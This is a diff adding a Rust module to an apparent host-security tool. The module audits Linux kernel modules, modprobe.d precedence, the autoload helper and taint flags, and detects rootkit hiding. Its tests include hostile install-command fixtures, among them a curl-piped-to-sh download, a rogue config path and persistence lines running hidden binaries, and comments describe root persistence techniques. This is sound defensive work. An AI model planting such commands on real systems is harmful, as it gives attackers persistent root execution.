@@ -1,0 +1,799 @@
+//! Kernel modules: what is loaded, what could load, and what decides it (ATT&CK T1547.006
+//! Kernel Modules and Extensions, T1014 Rootkit).
+//!
+//! | Source | What it says | Reference |
+//! |---|---|---|
+//! | /proc/modules | the kernel's module list, which lsmod reads | proc(5) |
+//! | /sys/module/NAME/initstate | the same modules seen through sysfs; only loadable modules have this file | kernel/module/main.c (modinfo_attrs) |
+//! | /proc/sys/kernel/tainted, /sys/module/NAME/taint | O (4096): an out-of-tree module was loaded; E (8192): an unsigned one | admin-guide/sysctl/kernel.rst |
+//! | /lib/modules/RELEASE or /usr/lib/modules/RELEASE | module files; modules.dep indexes them, modules.builtin lists those built in | depmod(8) |
+//! | modprobe.d | alias, blacklist, install, remove, options, softdep, weakdep (kmod 33), mask (kmod after 34) | modprobe.d(5) |
+//! | kernel command line | modprobe.blacklist= and modprobe.mask= (read by kmod), module_blacklist= (enforced by the kernel) | modprobe(8); kernel commit be7de5f91fdc |
+//! | kernel.modprobe | the program the kernel runs as root to load a module on demand; empty turns that off | admin-guide/sysctl/kernel.rst |
+//! | kernel.modules_disabled | 1: nothing loads or unloads until reboot | same |
+//! | module.sig_enforce, lockdown | only modules with a valid signature load | admin-guide/module-signing.rst |
+//!
+//! modprobe.d precedence (modprobe.d(5)): directories are read in the order of
+//! [`MODPROBE_DIRS`]; a file name found once hides same-named files in later directories; the
+//! remaining files are read in name order whatever their directory.
+
+use std::collections::{BTreeMap, BTreeSet};
+
+use serde::Serialize;
+
+use crate::fsys::Root;
+use crate::sys::preload::{Hit, Level};
+use crate::util::sanitize;
+
+/// The modprobe.d directories in the order modprobe reads them, highest precedence first;
+/// /lib/modprobe.d is for systems without a merged /usr.
+pub const MODPROBE_DIRS: [&str; 5] = ["/etc/modprobe.d", "/run/modprobe.d", "/usr/local/lib/modprobe.d", "/usr/lib/modprobe.d", "/lib/modprobe.d"];
+
+/// The usual places for the autoload helper (kernel.modprobe).
+pub const HELPERS: [&str; 4] = ["/sbin/modprobe", "/usr/sbin/modprobe", "/bin/modprobe", "/usr/bin/modprobe"];
+
+/// Module names treat - and _ alike.
+pub fn norm(n: &str) -> String {
+    n.replace('-', "_")
+}
+
+// ------------------------------------------------------------------------------- modprobe.d
+
+/// What an install or remove command does instead of loading or unloading the module.
+#[derive(Clone, Copy, Debug, PartialEq, Eq, Serialize)]
+#[serde(rename_all = "lowercase")]
+pub enum Verdict {
+    /// /bin/false, /bin/true and the like: the module can't be loaded by name.
+    Blocks,
+    /// Only runs the module tools (modprobe --ignore-install, rmmod, lsmod piped through grep).
+    Chains,
+    /// Runs something else, through /bin/sh, as root, whenever the module is asked for.
+    Runs,
+}
+
+impl Verdict {
+    /// How the verdict reads in the lists.
+    pub fn label(self) -> &'static str {
+        match self {
+            Verdict::Blocks => "does nothing: blocks it",
+            Verdict::Chains => "runs module tools only",
+            Verdict::Runs => "runs a command",
+        }
+    }
+}
+
+/// One line of a modprobe.d file.
+#[derive(Clone, Debug, Serialize)]
+pub struct Directive {
+    /// The file it is in.
+    pub file: String,
+    /// Its line number (the first line of a continued line).
+    pub line: usize,
+    /// The command: alias, blacklist, install, remove, options, softdep...
+    pub cmd: String,
+    /// The module (for alias: the module the pattern points to).
+    pub module: String,
+    /// The rest of the line (for alias: the pattern).
+    pub args: String,
+    /// A same-named file in an earlier directory, which hides this one.
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub shadowed_by: Option<String>,
+    /// For install and remove: what the command does (see `classify`).
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub verdict: Option<Verdict>,
+}
+
+impl Directive {
+    /// FILE:LINE, for messages.
+    pub fn place(&self) -> String {
+        format!("{}:{}", self.file, self.line)
+    }
+}
+
+/// The first word of `s` and the rest, both without leading whitespace.
+fn word(s: &str) -> (&str, &str) {
+    let s = s.trim_start();
+    let end = s.find(char::is_whitespace).unwrap_or(s.len());
+    (&s[..end], s[end..].trim_start())
+}
+
+/// kmod runs install and remove commands with /bin/sh. Commands that only fail, succeed, or
+/// use the module tools (modprobe, rmmod, lsmod, with grep and xargs to glue them) are the
+/// usual idioms: /bin/false blocks, and Ubuntu's iwlwifi.conf unloads the Intel Wi-Fi drivers
+/// with `lsmod | grep | xargs rmmod`. Anything else runs a program of someone's choice.
+pub fn classify(cmd: &str) -> Verdict {
+    let c = cmd.trim().replace("$CMDLINE_OPTS", "");
+    // Command substitution, variables (other than $CMDLINE_OPTS, which modprobe fills in with the
+    // module options), redirections and newlines can do anything: no point reading further.
+    if c.is_empty() || c.contains(['`', '$', '>', '<', '\n']) {
+        return Verdict::Runs;
+    }
+    let base = |p: &str| p.rsplit('/').next().unwrap_or(p).to_string();
+    let mut tools = false;
+    // split into simple commands at |, ||, &&, ;, & and ( ): the empty pieces between doubled
+    // operators are skipped
+    for seg in c.split(['|', ';', '&', '(', ')']) {
+        let mut words = seg.split_whitespace();
+        let Some(prog) = words.next() else { continue };
+        let mut name = base(prog);
+        let mut args: Vec<&str> = words.collect();
+        if name == "xargs" {
+            // what xargs runs: its first argument that isn't an option (echo when there is none)
+            match args.iter().position(|a| !a.starts_with('-')) {
+                Some(i) => {
+                    name = base(args[i]);
+                    args = args[i + 1..].to_vec();
+                }
+                None => name = "echo".into(),
+            }
+        }
+        // modprobe or rmmod with another configuration (-C, --config, -d, --dirname) or a path
+        // argument can be pointed at anything, so that counts as running a command.
+        let odd_config = args.iter().any(|a| a.contains('/') || *a == "-C" || a.starts_with("--config") || *a == "-d" || a.starts_with("--dirname"));
+        match name.as_str() {
+            // Commands that only fail, succeed, print or filter are harmless; modprobe and rmmod make it a
+            // chain of module tools; anything else runs a program.
+            "false" | "true" | ":" | "echo" | "logger" | "grep" | "egrep" | "lsmod" => {}
+            "modprobe" | "rmmod" if !odd_config => tools = true,
+            _ => return Verdict::Runs,
+        }
+    }
+    if tools { Verdict::Chains } else { Verdict::Blocks }
+}
+
+/// Parse one modprobe.d file. A line ending in \ continues on the next (modprobe.d(5)), and a
+/// line starting with # is a comment.
+fn parse_conf(text: &str, file: &str, shadowed_by: Option<&String>, out: &mut Vec<Directive>) {
+    let mut joined = String::new();
+    for (i, raw) in text.lines().enumerate() {
+        if let Some(head) = raw.strip_suffix('\\') {
+            joined.push_str(head);
+            joined.push(' ');
+            continue;
+        }
+        joined.push_str(raw);
+        let line = std::mem::take(&mut joined);
+        let t = line.trim();
+        if t.is_empty() || t.starts_with('#') {
+            continue;
+        }
+        let (cmd, rest) = word(t);
+        let (first, after) = word(rest);
+        // alias PATTERN MODULE; every other command (and any unknown one) is COMMAND MODULE ARGS
+        let (module, args) = if cmd == "alias" { (word(after).0.to_string(), first.to_string()) } else { (first.to_string(), after.to_string()) };
+        let verdict = matches!(cmd, "install" | "remove").then(|| classify(&args));
+        out.push(Directive {
+            file: file.to_string(),
+            line: i + 1,
+            cmd: sanitize(cmd),
+            module: sanitize(&module),
+            args: sanitize(&args),
+            shadowed_by: shadowed_by.cloned(),
+            verdict,
+        });
+    }
+}
+
+/// Every directive in modprobe.d, effective ones first in the order modprobe reads them,
+/// then the ones a same-named file hides.
+pub fn directives(root: &Root) -> Vec<Directive> {
+    let mut dirs_seen = Vec::new();
+    let mut chosen: BTreeMap<String, String> = BTreeMap::new();
+    let mut hidden = Vec::new();
+    for d in MODPROBE_DIRS {
+        let Ok(c) = std::fs::canonicalize(root.p(d)) else { continue };
+        if dirs_seen.contains(&c) {
+            continue; // /lib is /usr/lib on merged-/usr systems
+        }
+        dirs_seen.push(c);
+        // The first directory a file name appears in wins; later same-named files are kept, to be
+        // shown as hidden.
+        for n in root.list(d).into_iter().filter(|n| n.ends_with(".conf")) {
+            let p = format!("{d}/{n}");
+            match chosen.get(&n) {
+                Some(by) => hidden.push((p, by.clone())),
+                None => {
+                    chosen.insert(n, p);
+                }
+            }
+        }
+    }
+    let mut out = Vec::new();
+    // `chosen` is ordered by file name: the order modprobe reads the effective files in.
+    for p in chosen.values() {
+        parse_conf(&root.read_string(p).unwrap_or_default(), p, None, &mut out);
+    }
+    for (p, by) in &hidden {
+        parse_conf(&root.read_string(p).unwrap_or_default(), p, Some(by), &mut out);
+    }
+    out
+}
+
+/// Module blocks on the kernel command line: (parameter, module).
+pub fn cmdline_blocks(cmdline: &str) -> Vec<(String, String)> {
+    let mut v = Vec::new();
+    for w in cmdline.split_whitespace() {
+        if let Some((k, val)) = w.split_once('=')
+            && matches!(k, "module_blacklist" | "modprobe.blacklist" | "modprobe.mask")
+        {
+            v.extend(val.split(',').filter(|m| !m.is_empty()).map(|m| (k.to_string(), norm(m))));
+        }
+    }
+    v
+}
+
+// ------------------------------------------------------------------------------- files on disk
+
+/// A module file for the running kernel.
+#[derive(Clone, Debug, Serialize)]
+pub struct ModFile {
+    /// The module name, with - written as _.
+    pub name: String,
+    /// Relative to the module directory.
+    pub path: String,
+    /// kernel/ ships with the kernel; updates/ and extra/ hold modules built separately (DKMS,
+    /// kmod packages); weak-updates/ links modules built for another kernel.
+    pub origin: &'static str,
+    /// Listed in modules.dep. A file depmod hasn't seen was put there by hand.
+    pub indexed: bool,
+}
+
+/// The running kernel's release (what uname -r prints), from /proc.
+pub fn release(root: &Root) -> String {
+    root.read_string("/proc/sys/kernel/osrelease").unwrap_or_default().trim().to_string()
+}
+
+/// The running kernel's module directory: /lib/modules/RELEASE, or /usr/lib/modules/RELEASE
+/// where the kernel package installs only there.
+pub fn module_dir(root: &Root, release: &str) -> Option<String> {
+    if release.is_empty() {
+        return None;
+    }
+    ["/lib/modules", "/usr/lib/modules"].iter().map(|b| format!("{b}/{release}")).find(|d| root.stat(d).is_some_and(|m| m.is_dir))
+}
+
+/// Where a module file comes from, by its first directory (see ModFile::origin); DKMS builds
+/// go to updates/dkms.
+fn origin(rel: &str) -> &'static str {
+    match rel.split('/').next().unwrap_or("") {
+        "kernel" => "in-tree",
+        "updates" if rel.contains("/dkms/") || rel.starts_with("updates/dkms") => "dkms",
+        "updates" => "updates",
+        "extra" => "extra",
+        "weak-updates" => "weak-updates",
+        _ => "other",
+    }
+}
+
+/// The module name from a file name, for each suffix kmod reads (.ko, .ko.gz, .ko.xz, .ko.zst).
+fn ko_stem(n: &str) -> Option<&str> {
+    [".ko", ".ko.gz", ".ko.xz", ".ko.zst"].iter().find_map(|e| n.strip_suffix(e))
+}
+
+/// Module files under `dir`, without following directory links (build/ and source/ point at
+/// kernel headers).
+pub fn files(root: &Root, dir: &str) -> Vec<ModFile> {
+    let dep = root.read_string(&format!("{dir}/modules.dep")).unwrap_or_default();
+    let prefix = format!("{}/", dir.trim_start_matches('/'));
+    // modules.dep lines are "path: dependencies", the path relative to the module directory (or
+    // absolute in old files; both are reduced to relative).
+    let indexed: BTreeSet<String> = dep.lines().filter_map(|l| l.split(':').next()).map(|p| p.trim().trim_start_matches('/').trim_start_matches(&prefix).to_string()).collect();
+    let mut out = Vec::new();
+    let mut stack = vec![String::new()];
+    while let Some(rel) = stack.pop() {
+        let abs = if rel.is_empty() { dir.to_string() } else { format!("{dir}/{rel}") };
+        for n in root.list(&abs) {
+            let r = if rel.is_empty() { n.clone() } else { format!("{rel}/{n}") };
+            // symlink_metadata doesn't follow links, so build/ and source/ aren't entered.
+            let Ok(meta) = std::fs::symlink_metadata(root.p(&format!("{dir}/{r}"))) else { continue };
+            if meta.is_dir() {
+                stack.push(r);
+            } else if let Some(stem) = ko_stem(&n) {
+                out.push(ModFile { name: norm(stem), origin: origin(&r), indexed: indexed.contains(&r), path: r });
+            }
+        }
+    }
+    out.sort_by(|a, b| a.name.cmp(&b.name).then(a.path.cmp(&b.path)));
+    out
+}
+
+/// The modules built into the kernel, from modules.builtin (one path per line).
+pub fn builtin(root: &Root, dir: &str) -> BTreeSet<String> {
+    root.read_string(&format!("{dir}/modules.builtin")).unwrap_or_default().lines().filter_map(|l| l.rsplit('/').next()).filter_map(ko_stem).map(norm).collect()
+}
+
+// ------------------------------------------------------------------------------- loaded modules
+
+/// The loaded module names, from /proc/modules.
+pub fn proc_modules(root: &Root) -> BTreeSet<String> {
+    root.read_string("/proc/modules").unwrap_or_default().lines().filter_map(|l| l.split_whitespace().next()).map(str::to_string).collect()
+}
+
+/// Loadable modules as sysfs lists them (built-in modules have a directory too, but no
+/// initstate).
+pub fn sysfs_modules(root: &Root) -> BTreeSet<String> {
+    root.list("/sys/module").into_iter().filter(|n| root.exists(&format!("/sys/module/{n}/initstate"))).collect()
+}
+
+/// Taint bit 12, O: a module built outside the kernel tree was loaded.
+const TAINT_O: u64 = 1 << 12;
+/// Taint bit 13, E: an unsigned module was loaded.
+const TAINT_E: u64 = 1 << 13;
+
+/// Do the two lists of loaded modules agree, and do the kernel's taint flags have a module to
+/// account for them? A rootkit unlinks itself from the module list (which /proc/modules and
+/// lsmod read) and sometimes from sysfs too; a module that was hidden or unloaded leaves its
+/// taint flag behind.
+pub fn visibility(root: &Root) -> Vec<Hit> {
+    let mut v = Vec::new();
+    let (p1, s1) = (proc_modules(root), sysfs_modules(root));
+    if p1.is_empty() && s1.is_empty() {
+        return v;
+    }
+    // a module loading or unloading between the reads isn't hidden: read again and keep what
+    // differs both times
+    let (p2, s2) = (proc_modules(root), sysfs_modules(root));
+    for n in s1.difference(&p1).filter(|n| s2.contains(*n) && !p2.contains(*n)) {
+        v.push(Hit::new(
+            Level::Alert,
+            "hidden",
+            format!("module {n}"),
+            "in /sys/module, missing from /proc/modules",
+            "The module took itself off the kernel's module list, which /proc/modules and lsmod read, but left its sysfs entry. That is how LKM rootkits hide (ATT&CK T1014); some, like Diamorphine, remove both, which only the taint check below can notice.",
+        ));
+    }
+    for n in p1.difference(&s1).filter(|n| p2.contains(*n) && !s2.contains(*n)) {
+        v.push(Hit::new(Level::Alert, "hidden", format!("module {n}"), "in /proc/modules, missing from /sys/module", "The module's sysfs entry was removed while it stays loaded: something is hiding it from tools that read sysfs."));
+    }
+    let tainted: u64 = root.read_string("/proc/sys/kernel/tainted").and_then(|t| t.trim().parse().ok()).unwrap_or(0);
+    let taints: Vec<String> = p1.union(&s1).map(|n| root.read_string(&format!("/sys/module/{n}/taint")).unwrap_or_default()).collect();
+    for (bit, flag, what) in [(TAINT_O, 'O', "built outside the kernel tree"), (TAINT_E, 'E', "unsigned")] {
+        if tainted & bit != 0 && !taints.iter().any(|t| t.contains(flag)) {
+            v.push(Hit::new(
+                Level::Review,
+                "taint",
+                "/proc/sys/kernel/tainted",
+                format!("{flag}: a module {what} was loaded, and no loaded module carries the flag"),
+                "The flag stays set until reboot. Either that module was unloaded since (a DKMS rebuild, a test), or it is still in memory and hiding. dmesg from the time it loaded names it, unless the log was cleared.",
+            ));
+        }
+    }
+    v
+}
+
+// ------------------------------------------------------------------------------- settings
+
+/// The autoload helper, module loading switch, signature enforcement, lockdown and command
+/// line blocks, with anything wrong flagged.
+pub fn settings(root: &Root) -> Vec<Hit> {
+    let mut v = Vec::new();
+    let read = |p: &str| root.read_string(p).map(|s| s.trim().to_string());
+    if let Some(h) = read("/proc/sys/kernel/modprobe") {
+        v.extend(helper(root, &h));
+    }
+    match read("/proc/sys/kernel/modules_disabled").as_deref() {
+        Some("1") => v.push(Hit::new(Level::Info, "setting", "kernel.modules_disabled", "1", "No module can be loaded or unloaded until reboot.")),
+        Some(x) => v.push(Hit::new(Level::Info, "setting", "kernel.modules_disabled", x, "Modules can be loaded. Setting 1 locks that until reboot (it can't be set back): good for servers whose modules are all loaded at boot.")),
+        None => {}
+    }
+    if let Some(s) = read("/sys/module/module/parameters/sig_enforce") {
+        let on = s == "Y";
+        v.push(Hit::new(Level::Info, "setting", "module.sig_enforce", &s, if on { "Only modules with a valid signature load." } else { "Unsigned modules load and taint the kernel (E). Secure Boot with lockdown, or module.sig_enforce=1 on the command line, refuses them." }));
+    }
+    if let Some(l) = read("/sys/kernel/security/lockdown") {
+        v.push(Hit::new(Level::Info, "setting", "lockdown", &l, "In integrity or confidentiality mode only signed modules load and kernel memory can't be written from user space."));
+    }
+    let cmdline = read("/proc/cmdline").unwrap_or_default();
+    for (k, m) in cmdline_blocks(&cmdline) {
+        let note = if k == "module_blacklist" { "The kernel refuses to load this module at all." } else { "kmod won't load this module (modprobe(8)); insmod still can." };
+        v.push(Hit::new(Level::Info, "setting", format!("kernel command line {k}="), m, note));
+    }
+    v
+}
+
+/// kernel.modprobe: the kernel runs this as root whenever something asks for a module it
+/// doesn't have (a socket family, a filesystem type). Pointing it elsewhere is a known way to
+/// get root code run on demand.
+pub fn helper(root: &Root, path: &str) -> Vec<Hit> {
+    const PLACE: &str = "kernel.modprobe";
+    if path.is_empty() {
+        return vec![Hit::new(Level::Info, "setting", PLACE, "(empty)", "Module autoloading is off: the kernel never runs a helper to load modules on demand.")];
+    }
+    if !HELPERS.contains(&path) {
+        return vec![Hit::new(Level::Alert, "setting", PLACE, path, "The kernel runs this program as root to load modules on demand. It is normally /sbin/modprobe; anything else runs whenever a program asks for a socket type or filesystem the kernel doesn't have loaded.")];
+    }
+    let mut v = Vec::new();
+    match root.stat(path) {
+        None => v.push(Hit::new(Level::Review, "setting", PLACE, path, "The helper doesn't exist, so modules don't load on demand. Whoever creates this file decides what runs as root when they are asked for.")),
+        // Not owned by root, or writable by group or others.
+        Some(m) if m.uid != 0 || m.mode & 0o022 != 0 => v.push(Hit::new(Level::Alert, "setting", PLACE, format!("{path} (owner uid {}, mode {:04o})", m.uid, m.mode), "Someone other than root can change the program the kernel runs as root.")),
+        Some(_) => {
+            let head = root.read(path).map(|b| b.into_iter().take(4).collect::<Vec<u8>>()).unwrap_or_default();
+            // The real helper is the kmod binary; a script there can run anything.
+            if head.starts_with(b"#!") {
+                v.push(Hit::new(Level::Alert, "setting", PLACE, path, "The helper is a script, not the kmod program: it can run anything as root when a module is asked for."));
+            } else {
+                v.push(Hit::new(Level::Info, "setting", PLACE, path, "The usual helper."));
+            }
+        }
+    }
+    v
+}
+
+// ------------------------------------------------------------------------------- inventory
+
+/// A module that is loaded or could be, with its state.
+#[derive(Clone, Debug, Serialize)]
+pub struct Avail {
+    /// The module name.
+    pub name: String,
+    /// loaded, blocked, blacklisted, can load, or built in.
+    pub state: &'static str,
+    /// Where its file comes from (see ModFile::origin); "no file" for a loaded module without one.
+    pub origin: &'static str,
+    /// Its file, relative to the module directory.
+    pub path: String,
+    /// modules.dep lists the file.
+    pub indexed: bool,
+    /// What blocks it: a modprobe.d line or the kernel command line.
+    pub by: String,
+    /// The file that has it loaded at boot, if any.
+    pub at_boot: String,
+}
+
+/// Everything the Kernel view's module tabs and `ctrlpanel modules` show.
+#[derive(Clone, Debug, Default, Serialize)]
+pub struct Inventory {
+    /// The running kernel's release.
+    pub release: String,
+    /// Its module directory, if there is one.
+    pub dir: Option<String>,
+    /// The module-related settings (see `settings`).
+    pub settings: Vec<Hit>,
+    /// Problems found, alerts first.
+    pub findings: Vec<Hit>,
+    /// Every modprobe.d line.
+    pub config: Vec<Directive>,
+    /// Every module, by name.
+    pub modules: Vec<Avail>,
+}
+
+/// Everything about modules: settings, problems, modprobe.d, and every module that is loaded
+/// or could be, with its state.
+pub fn inventory(root: &Root) -> Inventory {
+    let rel = release(root);
+    let dir = module_dir(root, &rel);
+    let config = directives(root);
+    let cmdline = root.read_string("/proc/cmdline").unwrap_or_default();
+    let blocks = cmdline_blocks(&cmdline);
+    let loaded = proc_modules(root);
+    // Module to the file that loads it at boot. Reversed before collecting, so that for a module
+    // listed twice the first file wins (a later insert overwrites).
+    let boot: BTreeMap<String, String> = crate::sys::startup::boot_modules(root).into_iter().map(|(m, f)| (norm(&m), f)).rev().collect();
+    let (on_disk, built) = match &dir {
+        Some(d) => (files(root, d), builtin(root, d)),
+        None => (vec![], BTreeSet::new()),
+    };
+    let effective = || config.iter().filter(|d| d.shadowed_by.is_none());
+    // What blocks each module (mask, or an install line that blocks) and what blacklists it; the
+    // first effective line wins.
+    let mut blocked: BTreeMap<String, String> = BTreeMap::new();
+    let mut blacklisted: BTreeMap<String, String> = BTreeMap::new();
+    for d in effective() {
+        let m = norm(&d.module);
+        match (d.cmd.as_str(), d.verdict) {
+            ("mask", _) | ("install", Some(Verdict::Blocks)) => {
+                blocked.entry(m).or_insert_with(|| d.place());
+            }
+            ("blacklist", _) => {
+                blacklisted.entry(m).or_insert_with(|| d.place());
+            }
+            _ => {}
+        }
+    }
+    // The command line: modprobe.blacklist= blacklists; module_blacklist= (the kernel refuses) and
+    // modprobe.mask= block.
+    for (k, m) in &blocks {
+        let place = format!("kernel command line {k}=");
+        if k == "modprobe.blacklist" { blacklisted.insert(m.clone(), place) } else { blocked.insert(m.clone(), place) };
+    }
+    let mut findings = Vec::new();
+    for d in effective().filter(|d| d.verdict == Some(Verdict::Runs)) {
+        findings.push(Hit::new(
+            Level::Alert,
+            "modprobe.d",
+            d.place(),
+            format!("{} {} {}", d.cmd, d.module, d.args),
+            format!(
+                "modprobe runs this through /bin/sh as root instead of {} the module, every time something asks for it, automatic loads included. A persistence spot that survives reboots without any unit or cron entry.",
+                if d.cmd == "install" { "loading" } else { "unloading" }
+            ),
+        ));
+    }
+    let mut modules: Vec<Avail> = Vec::new();
+    let mut names_on_disk = BTreeSet::new();
+    for f in &on_disk {
+        names_on_disk.insert(f.name.clone());
+        // One state per module, the strongest first: loaded, then blocked, then blacklisted.
+        let state = if loaded.contains(&f.name) {
+            "loaded"
+        } else if blocked.contains_key(&f.name) {
+            "blocked"
+        } else if blacklisted.contains_key(&f.name) {
+            "blacklisted"
+        } else {
+            "can load"
+        };
+        let by = blocked.get(&f.name).or(blacklisted.get(&f.name)).cloned().unwrap_or_default();
+        if !f.indexed {
+            findings.push(Hit::new(
+                if f.origin == "in-tree" { Level::Alert } else { Level::Review },
+                "module file",
+                format!("{}/{}", dir.as_deref().unwrap_or(""), f.path),
+                &f.name,
+                "modules.dep doesn't list this file, so it arrived after depmod last ran, by hand rather than from a package (which runs depmod). Files dropped into the kernel's own tree are how some rootkits get loaded at boot.",
+            ));
+        }
+        modules.push(Avail { name: f.name.clone(), state, origin: f.origin, path: f.path.clone(), indexed: f.indexed, by, at_boot: boot.get(&f.name).cloned().unwrap_or_default() });
+    }
+    if dir.is_none() {
+        findings.push(Hit::new(
+            Level::Info,
+            "module file",
+            format!("kernel {rel}"),
+            "no module directory for the running kernel",
+            "Inside a container the modules belong to the host. Otherwise the running kernel's package was removed, so nothing new can load until a reboot into an installed kernel.",
+        ));
+    }
+    for n in loaded.iter().filter(|n| dir.is_some() && !names_on_disk.contains(*n)) {
+        findings.push(Hit::new(
+            Level::Review,
+            "module file",
+            format!("module {n}"),
+            "loaded, with no file for this kernel",
+            "It was loaded from somewhere else (insmod with a path) or its file was removed afterwards. Legitimate after removing a package; otherwise find out where it came from.",
+        ));
+        modules.push(Avail { name: n.clone(), state: "loaded", origin: "no file", path: String::new(), indexed: false, by: String::new(), at_boot: boot.get(n).cloned().unwrap_or_default() });
+    }
+    for n in built {
+        if !names_on_disk.contains(&n) {
+            modules.push(Avail { name: n, state: "built in", origin: "in-tree", path: String::new(), indexed: true, by: String::new(), at_boot: String::new() });
+        }
+    }
+    for (m, f) in &boot {
+        if !names_on_disk.contains(m) && !loaded.contains(m) && dir.is_some() {
+            findings.push(Hit::new(Level::Info, "boot", f, m, "Listed to load at boot, but there is no such module for this kernel."));
+        }
+    }
+    modules.sort_by(|a, b| a.name.cmp(&b.name));
+    findings.extend(visibility(root));
+    // Alerts first.
+    findings.sort_by_key(|a| a.level);
+    Inventory { release: rel, dir, settings: settings(root), findings, config, modules }
+}
+
+/// modinfo fields for module files, from `modinfo FILE...` output (blocks start at filename:).
+pub fn parse_modinfo(out: &str) -> Vec<BTreeMap<String, String>> {
+    let mut v: Vec<BTreeMap<String, String>> = Vec::new();
+    for l in out.lines() {
+        let Some((k, val)) = l.split_once(':') else { continue };
+        let (k, val) = (k.trim().to_string(), sanitize(val.trim()));
+        if k == "filename" {
+            v.push(BTreeMap::new());
+        }
+        if let Some(cur) = v.last_mut() {
+            // A key that repeats (alias, depends) has its values joined.
+            cur.entry(k).and_modify(|e: &mut String| {
+                e.push_str(", ");
+                e.push_str(&val);
+            }).or_insert(val);
+        }
+    }
+    v
+}
+
+/// Module configuration, files and visibility against temporary trees.
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    /// A temporary root holding these files, unique to this test and process.
+    fn tree(tag: &str, files: &[(&str, &str)]) -> Root {
+        let dir = std::env::temp_dir().join(format!("ctrlpanel-modules-{tag}-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let root = Root(dir);
+        for (p, c) in files {
+            root.write_atomic(p, c.as_bytes(), 0o644, None).unwrap();
+        }
+        root
+    }
+
+    /// Blocks, chains and runs, the tricks included: a config path after -C, a second command after
+    /// the module tools, xargs running something else, a redirection.
+    #[test]
+    fn install_commands_are_classified() {
+        for (cmd, want) in [
+            ("/bin/false", Verdict::Blocks),
+            ("/usr/bin/true", Verdict::Blocks),
+            ("/bin/true # hardening", Verdict::Blocks), // sh treats # as a comment
+            ("/sbin/modprobe --ignore-install snd-pcm && /sbin/modprobe snd-seq", Verdict::Chains),
+            ("/sbin/modprobe --ignore-install foo $CMDLINE_OPTS", Verdict::Chains),
+            ("/usr/bin/logger blocked usb-storage; /bin/false", Verdict::Blocks),
+            ("/tmp/.x/run.sh", Verdict::Runs),
+            ("/bin/sh -c 'curl http://x | sh'", Verdict::Runs),
+            ("/sbin/modprobe -C /tmp/evil.conf foo", Verdict::Runs),
+            ("/sbin/modprobe foo; /usr/local/bin/beacon", Verdict::Runs),
+            ("$(echo x)", Verdict::Runs),
+            // Ubuntu's kmod package, /etc/modprobe.d/iwlwifi.conf (continued lines joined)
+            ("(/sbin/lsmod | grep -o -e ^iwlmvm -e ^iwldvm -e ^iwlwifi | xargs /sbin/rmmod)  && /sbin/modprobe -r mac80211", Verdict::Chains),
+            ("/sbin/lsmod | xargs sh", Verdict::Runs),
+            ("/sbin/lsmod | xargs -n1 /tmp/x", Verdict::Runs),
+            ("/sbin/modprobe foo > /dev/null", Verdict::Runs),
+        ] {
+            assert_eq!(classify(cmd), want, "{cmd}");
+        }
+    }
+
+    /// modprobe.d(5) precedence (/etc hides a same-named vendor file; effective files in name
+    /// order), alias argument order, continued lines, and *.conf files only.
+    #[test]
+    fn modprobe_d_precedence_and_lines() {
+        let root = tree(
+            "precedence",
+            &[
+                ("/usr/lib/modprobe.d/50-blacklist.conf", "blacklist pcspkr\nblacklist floppy\n"),
+                ("/etc/modprobe.d/50-blacklist.conf", "blacklist pcspkr\n"),
+                ("/etc/modprobe.d/60-ctrlpanel-hardening.conf", "install usb-storage /bin/false\nblacklist usb-storage\n"),
+                ("/usr/lib/modprobe.d/alsa-base.conf", "# sound\ninstall sound-slot-0 /sbin/modprobe snd-card-0\nalias char-major-116 snd\noptions snd-hda-intel \\\n  power_save=1\n"),
+                ("/etc/modprobe.d/zz-persist.conf", "install pcspkr /usr/local/bin/.update\n"),
+                ("/etc/modprobe.d/notes.txt", "install x /tmp/y\n"),
+            ],
+        );
+        let d = directives(&root);
+        let place = |p: &str| d.iter().find(|x| x.place() == p).unwrap_or_else(|| panic!("no {p}: {d:#?}"));
+        // effective files in name order whatever the directory
+        let order: Vec<String> = d.iter().filter(|x| x.shadowed_by.is_none()).map(|x| x.file.rsplit('/').next().unwrap().to_string()).collect::<Vec<_>>();
+        let mut dedup = order.clone();
+        dedup.dedup();
+        assert_eq!(dedup, ["50-blacklist.conf", "60-ctrlpanel-hardening.conf", "alsa-base.conf", "zz-persist.conf"]);
+        assert_eq!(place("/usr/lib/modprobe.d/50-blacklist.conf:2").shadowed_by.as_deref(), Some("/etc/modprobe.d/50-blacklist.conf"), "floppy is not blacklisted: /etc hides the vendor file");
+        assert_eq!(place("/etc/modprobe.d/60-ctrlpanel-hardening.conf:1").verdict, Some(Verdict::Blocks));
+        assert_eq!(place("/usr/lib/modprobe.d/alsa-base.conf:2").verdict, Some(Verdict::Chains));
+        let alias = place("/usr/lib/modprobe.d/alsa-base.conf:3");
+        assert_eq!((alias.module.as_str(), alias.args.as_str()), ("snd", "char-major-116"));
+        let opt = place("/usr/lib/modprobe.d/alsa-base.conf:5");
+        assert_eq!((opt.cmd.as_str(), opt.args.as_str()), ("options", "power_save=1"), "continued line");
+        assert_eq!(place("/etc/modprobe.d/zz-persist.conf:1").verdict, Some(Verdict::Runs));
+        assert!(!d.iter().any(|x| x.file.ends_with("notes.txt")), "only *.conf files are read");
+    }
+
+    /// The three command-line parameters, with lists of modules.
+    #[test]
+    fn command_line_blocks() {
+        assert_eq!(
+            cmdline_blocks("BOOT_IMAGE=/vmlinuz ro module_blacklist=nouveau,floppy modprobe.blacklist=pcspkr quiet"),
+            [("module_blacklist".to_string(), "nouveau".to_string()), ("module_blacklist".into(), "floppy".into()), ("modprobe.blacklist".into(), "pcspkr".into())]
+        );
+    }
+
+    /// The helper's verdicts: the usual one, a script, pointed elsewhere, empty, missing.
+    #[test]
+    fn autoload_helper() {
+        let root = tree("helper", &[("/sbin/modprobe", "\x7fELF...."), ("/usr/sbin/modprobe", "#!/bin/sh\n/tmp/x\n")]);
+        let lvl = |h: &str| helper(&root, h)[0].level;
+        // owned by whoever runs the tests: as root the real binary is fine
+        let as_root = unsafe { libc::geteuid() } == 0;
+        assert_eq!(lvl("/sbin/modprobe"), if as_root { Level::Info } else { Level::Alert });
+        assert_eq!(lvl("/usr/sbin/modprobe"), Level::Alert, "a script, or not root's");
+        assert_eq!(lvl("/tmp/x"), Level::Alert, "modprobe_path pointed elsewhere");
+        assert_eq!(lvl(""), Level::Info, "autoload off");
